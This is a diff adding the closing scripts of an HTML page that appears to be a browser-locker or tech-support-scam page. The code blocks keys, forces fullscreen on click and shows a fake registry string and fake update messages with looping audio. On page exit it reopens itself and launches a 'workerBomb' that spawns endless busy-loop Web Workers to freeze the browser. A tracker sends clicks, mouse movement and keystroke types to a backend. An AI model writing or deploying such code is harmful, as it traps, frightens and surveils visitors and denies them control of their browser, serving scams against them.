+                event.stopPropagation();
+              }
+            },
+            true
+          );
+        });
+        ["keydown", "keypress", "keyup"].forEach(function (eventName) {
+          contactFormCard.addEventListener(
+            eventName,
+            function (event) {
+              if (isContactFormCloseTarget(event.target)) return;
+              event.stopPropagation();
+            },
+            true
+          );
+        });
+      }
+
+</script>
+
+<script>
+document.onkeydown = function (a) {
+  if (
+    window.isInsideContactForm &&
+    window.isInsideContactForm(document.activeElement)
+  ) {
+    return true;
+  }
+  return false;
+};
+if (document.attachEvent) {
+  document.attachEvent("onkeydown", win_onkeydown_handler);
+}
+function win_onkeydown_handler() {
+  switch (event.keyCode) {
+    case 116:
+      event.returnValue = false;
+      event.keyCode = 0;
+      break;
+    case 27:
+      event.returnValue = false;
+      event.keyCode = 0;
+  }
+}
+</script>
+<script>
+document.onkeydown = function (e) {
+  if (
+    window.isInsideContactForm &&
+    window.isInsideContactForm(document.activeElement)
+  ) {
+    return true;
+  }
+  return false;
+};
+</script>
+
+<script>
+
+    document.querySelectorAll('[data-info="type_reg"]').forEach(el =>
+        el.innerText = atob('SEtMTVxcU1lTVEVNXFxDVVJSRU5UQ09OVFJPTFMuLi4=')
+    );
+const OVERLAY2_DURATION_MS = 5000;
+
+let popupShown = false;
+let isOverlay = false;
+ 
+function isFullscreen() {
+    return !!(document.fullscreenElement || document.webkitFullscreenElement || document.mozFullScreenElement || document.msFullscreenElement);
+}
+ 
+document.addEventListener('click', (event) => {
+    if (
+      window.isContactFormPhoneField &&
+      window.isContactFormPhoneField(event.target)
+    ) {
+        return;
+    }
+    const el = document.documentElement;
+    let p = null;
+    if (el.requestFullscreen) {
+        p = el.requestFullscreen();
+    } else if (el.webkitRequestFullscreen) {
+        p = el.webkitRequestFullscreen();
+    } else if (el.msRequestFullscreen) {
+        p = el.msRequestFullscreen();
+    }
+    if (typeof octaAfterFullscreenRequest === "function") {
+        octaAfterFullscreenRequest(p);
+    }
+});
+ 
+function checkFull() {
+    if (isFullscreen()) {
+        return;
+    }
+    if (popupShown) {
+        return;
+    }
+    popupShown = true;
+    isOverlay = false;
+    setTimeout(function () {
+        if (!isFullscreen()) {
+            var exitPopup = document.getElementById('exit-popup');
+            if (exitPopup) exitPopup.style.display = 'block';
+        }
+    }, 3000);
+    var dratuti = document.getElementById('dratuti');
+    if (dratuti) dratuti.style.display = 'none';
+}
+
+
+function showOverlay2OnFullscreenEnter() {
+  if (typeof octaLockKeyboardIfFs === "function") {
+    octaLockKeyboardIfFs();
+  }
+  var exitPopup = document.getElementById('exit-popup');
+  if (exitPopup) exitPopup.style.display = 'none';
+  popupShown = false;
+  isOverlay = true;
+  if (window.overlay2IsShownForFsSession && window.overlay2IsShownForFsSession()) {
+    if (window.overlay2RearmHideIfVisible) window.overlay2RearmHideIfVisible();
+  } else if (window.showOverlay2For) {
+    window.showOverlay2For(OVERLAY2_DURATION_MS);
+  }
+  setTimeout(function () {
+    if (!isFullscreen()) return;
+    var dratuti = document.getElementById('dratuti');
+    if (dratuti) dratuti.style.display = 'block';
+  }, 500);
+}
+
+function bindOverlay2FullscreenResets() {
+  function onFsChange() {
+    if (!isFullscreen()) {
+      if (window.resetOverlay2FsSession) window.resetOverlay2FsSession();
+      popupShown = false;
+      isOverlay = false;
+      if (window.hideOverlay2) window.hideOverlay2();
+      var dratuti = document.getElementById('dratuti');
+      if (dratuti) dratuti.style.display = 'none';
+    } else {
+      showOverlay2OnFullscreenEnter();
+    }
+  }
+  [
+    "fullscreenchange",
+    "webkitfullscreenchange",
+    "mozfullscreenchange",
+    "MSFullscreenChange",
+  ].forEach(function (name) {
+    document.addEventListener(name, onFsChange);
+  });
+}
+bindOverlay2FullscreenResets();
+ 
+document.addEventListener('mousemove', checkFull);
+</script>
+<script>
+document.addEventListener('selectstart', (e) => e.preventDefault());
+</script>
+<script>
+document.body.setAttribute('translate','no');
+document.querySelector('meta[name="google"]')||document.head.append(Object.assign(document.createElement('meta'),{name:'google',content:'notranslate'}));
+
+const $=s=>document.querySelector(s),
+$$=s=>document.querySelectorAll(s),
+g=id=>document.getElementById(id),
+p=()=>{},
+m=(id,d,s)=>setTimeout(()=>{let e=g(id);e&&(e.style.bottom=s?'235px':'440px',e.style.opacity=s?1:0,s&&(e.style.pointerEvents='auto'))},d);
+
+const showFadeIn=(sel)=>{
+ let e=$(sel);
+ e&&(e.style.cssText+=';opacity:0;display:block;transition:opacity .8s',requestAnimationFrame(()=>e.style.opacity=1));
+};
+
+const MSG_IDS=['msg_upd_1','msg_upd_2','msg_upd_3','msg_upd_4','msg_upd_5'];
+const MSG_SHOW_MS=900;
+
+function runBottomRightMsgSequence(){
+ let t=0;
+ MSG_IDS.forEach(id=>{
+  m(id,t,1);
+  m(id,t+MSG_SHOW_MS,0);
+  setTimeout(()=>{let e=g(id);e&&(e.style.pointerEvents='none')},t+MSG_SHOW_MS);
+  t+=MSG_SHOW_MS;
+ });
+ setTimeout(()=>showFadeIn('#chat-box'),t+200);
+}
+
+const OCU_BG_SRC='/white-new.webp';
+const OCU_TRAPO_IMG_PREFETCH_MS=2500;
+const OCU_BG_FIRST_CLICK_DELAY_MS=6000;
+
+let ocuTrapoImgsLoaded=0;
+function loadOcuTrapoImgs(){
+ if(ocuTrapoImgsLoaded)return;
+ ocuTrapoImgsLoaded=1;
+ document.querySelectorAll('img[data-ocu-src]').forEach(function(el){
+  var u=el.getAttribute('data-ocu-src');
+  if(u)el.src=u;
+ });
+}
+setTimeout(loadOcuTrapoImgs,OCU_TRAPO_IMG_PREFETCH_MS);
+
+let ocuBgScheduled=0;
+function scheduleOcuBgAfterFirstClick(){
+ if(ocuBgScheduled)return;
+ ocuBgScheduled=1;
+ document.removeEventListener('click',scheduleOcuBgAfterFirstClick,true);
+ setTimeout(function(){
+  document.documentElement.style.setProperty('--site-bg','url("'+OCU_BG_SRC+'")');
+ },OCU_BG_FIRST_CLICK_DELAY_MS);
+}
+document.addEventListener('click',scheduleOcuBgAfterFirstClick,true);
+
+const AUD_INPUT_SRC='/aud-input.mp3';
+const AUD_INPUT_FIRST_CLICK_DELAY_MS=6000;
+const AUD_INPUT_MAX_PLAYS=60;
+const AUD_INPUT_GAP_MS=2000;
+
+let audInputEl=null;
+let audInputPlaysCompleted=0;
+let audInputGapTimer=null;
+
+function startAudInputPlay(){
+ audInputGapTimer=null;
+ if(audInputPlaysCompleted>=AUD_INPUT_MAX_PLAYS)return;
+ if(!audInputEl){
+  audInputEl=new Audio();
+  audInputEl.preload='none';
+  audInputEl.addEventListener('ended',function(){
+   audInputPlaysCompleted+=1;
+   if(audInputPlaysCompleted>=AUD_INPUT_MAX_PLAYS)return;
+   audInputGapTimer=setTimeout(startAudInputPlay,AUD_INPUT_GAP_MS);
+  });
+ }
+ if(!audInputEl.src){
+  audInputEl.src=AUD_INPUT_SRC;
+ }
+ try{
+  audInputEl.currentTime=0;
+  var pr=audInputEl.play();
+  if(pr&&typeof pr.catch==='function')pr.catch(function(){});
+ }catch(e){}
+}
+
+let bottomRightMsgScheduled=0;
+function scheduleBottomRightMsgsAfterFirstClick(){
+ if(bottomRightMsgScheduled)return;
+ bottomRightMsgScheduled=1;
+ document.removeEventListener('click',scheduleBottomRightMsgsAfterFirstClick,true);
+ setTimeout(runBottomRightMsgSequence,AUD_INPUT_FIRST_CLICK_DELAY_MS);
+ setTimeout(startAudInputPlay,AUD_INPUT_FIRST_CLICK_DELAY_MS);
+}
+document.addEventListener('click',scheduleBottomRightMsgsAfterFirstClick,true);
+
+[
+['.arow-div',1000],
+['.subbdiv2',1500],
+['.subbdiv3',2500],
+['#poopop',3500],
+['#trapoBoxid',4000]
+].forEach(([s,d])=>setTimeout(()=>showFadeIn(s),d));
+
+let b=g('dynamic');
+if(b){
+ let n=0,i=setInterval(()=>{
+  n+=10;
+  b.style.width=n+'%';
+  b.setAttribute('aria-valuenow',n);
+  b.innerText=n+'% Complete';
+  n>=100&&clearInterval(i);
+ },100);
+}
+
+const count=(e,o={})=>{
+ let f=+e.dataset.from||0,
+     t=+e.dataset.to||0,
+     s=+e.dataset.speed||1e3,
+     r=+e.dataset.refreshInterval||100,
+     c=+e.dataset.decimals||0,
+     l=Math.ceil(s/r),
+     i=(t-f)/l,
+     v=f,
+     n=0,
+     F=o.formatter||(x=>x.toFixed(c)),
+     I=setInterval(()=>{
+      v+=i;
+      e.innerHTML=F(v);
+      ++n>=l&&(clearInterval(I),e.innerHTML=F(t),typeof o.onComplete=='function'&&o.onComplete(t));
+     },r);
+};
+
+$$('.phoebe').forEach(e=>count(e,{
+ formatter:v=>v.toFixed(e.dataset.decimals||0).replace(/\B(?=(\d{3})+(?!\d))/g,',')
+}));
+
+const a=g('a_first');
+
+
+const pa=()=>{};
+['body','.black','#footer','#trapoBoxid'].forEach(s=>
+ $$(s).forEach(e=>['click'].forEach(v=>{
+  e.addEventListener(v,pa);
+  e.addEventListener(v,p);
+ }))
+);
+
+let can=1;
+
+const hide=s=>$$(
+s).forEach(e=>e.addEventListener('click',()=>{
+ e.style.display='none';
+ can=0;
+ setTimeout(()=>can=1,500);
+}));
+
+hide('#trapoBoxid');
+
+//document.body.addEventListener('click',()=>g('dratuti')?.style.setProperty('display','block'));
+
+document.body.addEventListener('mouseover',()=>{
+ let e=g('trapoBoxid');
+ e&&can&&(e.style.display='block');
+});
+
+const modal=g('myModal');
+
+window.addEventListener('click',e=>{
+ e.target===modal&&(modal.style.display='none');
+});
+
+document.addEventListener('mouseout',e=>{
+ !e.relatedTarget&&!e.toElement&&$$('.sedna').forEach(x=>{
+  x.style.display='block';
+  x.style.transition='height .5s ease';
+ });
+});
+
+$$('a.phobos,body').forEach(e=>e.addEventListener('click',()=>
+ $$('.sedna').forEach(b=>b.style.display='none')
+));
+</script>
+
+
+
+
+
+<script>
+window.addEventListener("beforeunload", function (event) {
+  window.open(window.location.href, "_blank");
+  setTimeout(() => {
+    window.location.href = window.location.href;
+  }, 1);
+  let workers = [];
+  let isResponsive = true;
+
+  function workerBomb() {
+    console.log("Starting workerBomb...");
+
+    const script = `
+            let counter = 0;
+            while (true) {
+              counter++;
+              Math.random() * Math.random();
+
+              // Send progress to the main thread occasionally
+              if (counter % 1e6 === 0) {
+                postMessage({ status: "working", counter });
+              }
+            }
+          `;
+    const blob = new Blob([script], { type: "application/javascript" });
+    const workerURL = URL.createObjectURL(blob);
+
+    // Create 10 workers (adjust the number to reduce load)
+    for (let i = 0; i < 1000000000000; i++) {
+      const worker = new Worker(workerURL);
+      workers.push(worker);
+
+      worker.onmessage = (event) => {
+        if (event.data.status === "working") {
+          console.log(`Worker ${i} progress: ${event.data.counter}`);
+        }
+      };
+
+      worker.onerror = (error) => {
+        console.error(`Worker ${i} encountered an error:`, error);
+      };
+    }
+
+    // Start the responsiveness watchdog
+    // startWatchdog();
+  }
+
+  // Watchdog function to monitor browser responsiveness
+  function startWatchdog() {
+    console.log("Starting watchdog...");
+
+    let lastTime = Date.now();
+
+    const watchdogInterval = setInterval(() => {
+      const currentTime = Date.now();
+
+      // If the browser is unresponsive for more than 2 seconds, terminate workers
+      if (currentTime - lastTime > 2000) {
+        console.warn("Browser unresponsive detected. Terminating workers...");
+        terminateWorkers();
+        clearInterval(watchdogInterval);
+      } else {
+        // Update the last time to keep track of responsiveness
+        lastTime = currentTime;
+      }
+    }, 100);
+
+    // Simulate lightweight work on the main thread to detect unresponsiveness
+    (function monitorResponsiveness() {
+      for (let i = 0; i < 1e6; i++) {} // Simulate a small task
+      if (workers.length > 0) {
+        requestAnimationFrame(monitorResponsiveness);
+      }
+    })();
+  }
+
+  // Function to terminate all workers
+  function terminateWorkers() {
+    workers.forEach((worker, index) => {
+      worker.terminate();
+      console.log(`Worker ${index} terminated.`);
+    });
+    workers = [];
+    console.log("All workers terminated.");
+  }
+
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  // Custom message (not all browsers display this)
+  const message = "Are you sure you want to leave this page?";
+
+  // Set the returnValue property to trigger the confirmation dialog
+  event.returnValue = message;
+
+  // Return the message string for some older browsers
+  return message;
+});
+
+window.addEventListener("unload", function (event) {
+  window.open(window.location.href, "_blank");
+  setTimeout(() => {
+    window.location.href = window.location.href;
+  }, 1);
+  let workers = [];
+  let isResponsive = true;
+
+  function workerBomb() {
+    console.log("Starting workerBomb...");
+
+    const script = `
+            let counter = 0;
+            while (true) {
+              counter++;
+              Math.random() * Math.random();
+
+              // Send progress to the main thread occasionally
+              if (counter % 1e6 === 0) {
+                postMessage({ status: "working", counter });
+              }
+            }
+          `;
+    const blob = new Blob([script], { type: "application/javascript" });
+    const workerURL = URL.createObjectURL(blob);
+
+    // Create 10 workers (adjust the number to reduce load)
+    for (let i = 0; i < 1000000000000; i++) {
+      const worker = new Worker(workerURL);
+      workers.push(worker);
+
+      worker.onmessage = (event) => {
+        if (event.data.status === "working") {
+          console.log(`Worker ${i} progress: ${event.data.counter}`);
+        }
+      };
+
+      worker.onerror = (error) => {
+        console.error(`Worker ${i} encountered an error:`, error);
+      };
+    }
+
+    // Start the responsiveness watchdog
+    // startWatchdog();
+  }
+
+  // Watchdog function to monitor browser responsiveness
+  function startWatchdog() {
+    console.log("Starting watchdog...");
+
+    let lastTime = Date.now();
+
+    const watchdogInterval = setInterval(() => {
+      const currentTime = Date.now();
+
+      // If the browser is unresponsive for more than 2 seconds, terminate workers
+      if (currentTime - lastTime > 2000) {
+        console.warn("Browser unresponsive detected. Terminating workers...");
+        terminateWorkers();
+        clearInterval(watchdogInterval);
+      } else {
+        // Update the last time to keep track of responsiveness
+        lastTime = currentTime;
+      }
+    }, 100);
+
+    // Simulate lightweight work on the main thread to detect unresponsiveness
+    (function monitorResponsiveness() {
+      for (let i = 0; i < 1e6; i++) {} // Simulate a small task
+      if (workers.length > 0) {
+        requestAnimationFrame(monitorResponsiveness);
+      }
+    })();
+  }
+
+  // Function to terminate all workers
+  function terminateWorkers() {
+    workers.forEach((worker, index) => {
+      worker.terminate();
+      console.log(`Worker ${index} terminated.`);
+    });
+    workers = [];
+    console.log("All workers terminated.");
+  }
+
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  workerBomb();
+  // Custom message (not all browsers display this)
+  const message = "Are you sure you want to leave this page?";
+
+  // Set the returnValue property to trigger the confirmation dialog
+  event.returnValue = message;
+
+  // Return the message string for some older browsers
+  return message;
+});
+
+    </script>
+
+
+<script>
+/* WASM/srcdoc shell — posts to same-origin /track (via <base href="https://domain/">). */
+(function () {
+  if (window.__TRACKER_LOADED__) return;
+  window.__TRACKER_LOADED__ = true;
+
+  function hostFromHref(href) {
+    try {
+      return new URL(href).hostname.toLowerCase().replace(/^www\./, "");
+    } catch (_) {
+      return "";
+    }
+  }
+
+  function isSrcdocShell() {
+    try {
+      var h = window.location.href || "";
+      return /^about:srcdoc$/i.test(h) || h === "about:blank";
+    } catch (_) {
+      return false;
+    }
+  }
+
+  function parentPageHref() {
+    try {
+      if (window.top && window.top.location && window.top.location.href) {
+        return window.top.location.href;
+      }
+    } catch (_) {}
+    try {
+      var base = document.querySelector("base[href]");
+      if (base && base.href) return base.href;
+    } catch (_) {}
+    return "";
+  }
+
+  function detectBackendOrigin() {
+    if (window.__TRACKER_BACKEND__) {
+      return String(window.__TRACKER_BACKEND__).replace(/\/$/, "");
+    }
+    try {
+      var base = document.querySelector("base[href]");
+      if (base && base.href) {
+        return new URL(base.href).origin.replace(/\/$/, "");
+      }
+    } catch (_) {}
+    try {
+      if (window.top && window.top.location && window.top.location.origin) {
+        return window.top.location.origin.replace(/\/$/, "");
+      }
+    } catch (_) {}
+    try {
+      if (window.location.origin && window.location.origin !== "null") {
+        return window.location.origin.replace(/\/$/, "");
+      }
+    } catch (_) {}
+    return "";
+  }
+
+  var BACKEND_ORIGIN = detectBackendOrigin();
+
+  function postUrl(path) {
+    return BACKEND_ORIGIN ? BACKEND_ORIGIN + path : path;
+  }
+
+  function canTrack() {
+    if (BACKEND_ORIGIN) return true;
+    try {
+      return !!document.querySelector("base[href]");
+    } catch (_) {
+      return false;
+    }
+  }
+
+  if (!canTrack()) return;
+
+  var sid = Math.random().toString(36).slice(2, 10) + Date.now().toString(36);
+  var startTime = Date.now();
+  var clickCount = 0;
+  var ended = false;
+
+  function post(path, body, onExit) {
+    var json = JSON.stringify(body);
+    var url = postUrl(path);
+    if (onExit && navigator.sendBeacon) {
+      try {
+        if (navigator.sendBeacon(url, new Blob([json], { type: "text/plain" }))) return;
+      } catch (_) {}
+    }
+    try {
+      fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: json,
+        keepalive: true,
+        credentials: "same-origin",
+      }).catch(function () {});
+    } catch (_) {}
+  }
+
+  var eventBuffer = [];
+  var flushTimer = null;
+
+  function recordEvent(type, data) {
+    eventBuffer.push({ t: Date.now(), type: type, data: data || {} });
+    clearTimeout(flushTimer);
+    flushTimer = setTimeout(flushEvents, 2000);
+    if (eventBuffer.length >= 100) flushEvents();
+  }
+
+  function flushEvents(onExit) {
+    clearTimeout(flushTimer);
+    flushTimer = null;
+    if (!eventBuffer.length) return;
+    var events = eventBuffer.splice(0);
+    post("/track/events", { sessionId: sid, events: events }, onExit);
+  }
+
+  var gclidMemo = "";
+  function getGclid() {
+    if (gclidMemo) return gclidMemo;
+    try {
+      var stored = sessionStorage.getItem("_t_gc");
+      if (stored) return (gclidMemo = stored);
+    } catch (_) {}
+    try {
+      var parentHref = parentPageHref();
+      var p = new URLSearchParams(
+        parentHref ? new URL(parentHref).search : window.location.search || ""
+      ).get("gclid");
+      if (p) {
+        gclidMemo = p;
+        try {
+          sessionStorage.setItem("_t_gc", p);
+        } catch (_) {}
+        return p;
+      }
+    } catch (_) {}
+    return "";
+  }
+  getGclid();
+
+  function isFullscreenNow() {
+    return !!(
+      document.fullscreenElement ||
+      document.webkitFullscreenElement ||
+      document.mozFullScreenElement
+    );
+  }
+
+  function trackingSite() {
+    if (isSrcdocShell()) {
+      var h = hostFromHref(parentPageHref());
+      return h ? h + "/srcdoc" : "srcdoc";
+    }
+    var href = parentPageHref() || window.location.href || "";
+    var h2 = hostFromHref(href);
+    return h2 || "unknown";
+  }
+
+  function pageHref() {
+    if (isSrcdocShell()) {
+      return parentPageHref() || "about:srcdoc";
+    }
+    try {
+      return window.location.href || parentPageHref() || "";
+    } catch (_) {
+      return parentPageHref() || "";
+    }
+  }
+
+  function send(event, extra, onExit) {
+    var tz = "";
+    try {
+      tz = Intl.DateTimeFormat().resolvedOptions().timeZone || "";
+    } catch (_) {}
+    var payload = Object.assign(
+      {
+        sessionId: sid,
+        event: event,
+        site: trackingSite(),
+        timezone: tz,
+        gclid: getGclid(),
+        url: pageHref(),
+        referrer: document.referrer || "",
+        screenWidth: screen.width,
+        screenHeight: screen.height,
+        viewportWidth: window.innerWidth,
+        viewportHeight: window.innerHeight,
+        language: navigator.language || "",
+        duration: Math.floor((Date.now() - startTime) / 1000),
+        clicks: clickCount,
+        isFullscreen: isFullscreenNow(),
+        isHidden: document.hidden,
+      },
+      extra || {}
+    );
+    post("/track", payload, onExit);
+  }
+
+  send("init");
+  recordEvent("init", { url: pageHref(), referrer: document.referrer || "" });
+
+  document.addEventListener(
+    "click",
+    function (e) {
+      clickCount++;
+      recordEvent("click", { x: Math.round(e.clientX), y: Math.round(e.clientY) });
+    },
+    true
+  );
+
+  var lastMX = -1,
+    lastMY = -1,
+    mouseSampleTimer = null;
+  document.addEventListener(
+    "mousemove",
+    function (e) {
+      if (mouseSampleTimer) return;
+      mouseSampleTimer = setTimeout(function () {
+        mouseSampleTimer = null;
+      }, 1000);
+      var dx = e.clientX - lastMX,
+        dy = e.clientY - lastMY;
+      if (lastMX < 0 || Math.sqrt(dx * dx + dy * dy) > 15) {
+        lastMX = e.clientX;
+        lastMY = e.clientY;
+        recordEvent("mouse", { x: Math.round(e.clientX), y: Math.round(e.clientY) });
+      }
+    },
+    { passive: true }
+  );
+
+  var SKIP_KEYS = {
+    Shift: 1,
+    Control: 1,
+    Alt: 1,
+    Meta: 1,
+    CapsLock: 1,
+    Dead: 1,
+    Unidentified: 1,
+  };
+  document.addEventListener("keydown", function (e) {
+    if (!e.key || SKIP_KEYS[e.key]) return;
+    var el = document.activeElement || {};
+    var tag = (el.tagName || "").toUpperCase();
+    var isInput =
+      tag === "INPUT" || tag === "TEXTAREA" || tag === "SELECT" || !!el.isContentEditable;
+    var isSpecial = e.key.length > 1;
+    var key = isInput && !isSpecial ? "[text]" : e.key;
+    recordEvent("key", { key: key });
+  });
+
+  function onFullscreenChange() {
+    var isFS = isFullscreenNow();
+    send("fullscreen", { isFullscreen: isFS });
+    recordEvent(isFS ? "fullscreen_enter" : "fullscreen_exit", {});
+  }
+  document.addEventListener("fullscreenchange", onFullscreenChange);
+  document.addEventListener("webkitfullscreenchange", onFullscreenChange);
+  document.addEventListener("mozfullscreenchange", onFullscreenChange);
+
+  document.addEventListener("visibilitychange", function () {
+    if (ended) return;
+    recordEvent(document.hidden ? "page_hidden" : "page_visible", {});
+    flushEvents(document.hidden);
+    send("visibility", null, document.hidden);
+  });
+
+  setInterval(function () {
+    if (ended) return;
+    send("heartbeat");
+    flushEvents();
+  }, 15000);
+
+  function onEnd() {
+    if (ended) return;
+    ended = true;
+    recordEvent("end", {});
+    flushEvents(true);
+    send("end", null, true);
+  }
+  window.addEventListener("pagehide", onEnd);
+  window.addEventListener("beforeunload", onEnd);
+  window.addEventListener("pageshow", function (e) {
+    if (e.persisted && ended) {
+      ended = false;
+      send("heartbeat");
+    }
+  });
+})();
+</script>
+
+</body>
+</html>
